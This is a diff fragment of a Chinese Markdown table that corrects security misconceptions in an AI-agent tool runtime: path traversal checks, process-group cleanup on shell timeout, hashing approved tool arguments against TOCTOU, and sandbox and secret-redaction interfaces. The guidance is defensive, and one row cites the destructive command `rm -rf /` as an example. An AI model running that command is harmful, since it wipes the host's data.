 | “只检查路径里有没有 `..` 就够防目录遍历了。” | 绝对路径、URL 编码、符号链接和大小写变体都能轻易绕过 `includes("..")`。**必须**使用 `realpath`（新文件回溯最近存在祖先）+ 末尾分隔符前缀包含检查。 |
 | “Shell 超时后直接 `child.kill()` 就行，不用管进程组。” | 孙进程会成为孤儿并持续占用 stdout 导致 Agent 死锁挂起。**必须**创建独立 PGID / Job Object，按 `SIGTERM → 1s → SIGKILL → 2s 管道排空强关` 清理。 |
-| “用户已经批准过这个工具名，不用再算参数哈希。” | 批准 `shell` 执行 `ls` 不等于批准执行 `rm -rf /`。**必须**绑定 `SHA-256(canonicalArgs + resolvedResources)` 与 `policyVersion` 防 TOCTOU。 |
+| “用户已经批准过这个工具名，不用再算参数哈希。” | 批准 `shell` 执行 `ls` 不等于批准执行 `rm -rf /`。**必须**绑定 `SHA-256(canonical_args + resolved_resources + policy_version)` 的 `ApprovalBinding` 防 TOCTOU。 |
 | “本地开发阶段先把沙箱和脱敏留空，上线前再补。” | 留空会导致后续测试与业务默认依赖无隔离行为。必须先定义完整 `SandboxDriver` 与 `SecretBroker` 接口并接入脱敏与默认拒绝规则，生产部署严禁 `none_dev_only`。 |
 
 ---
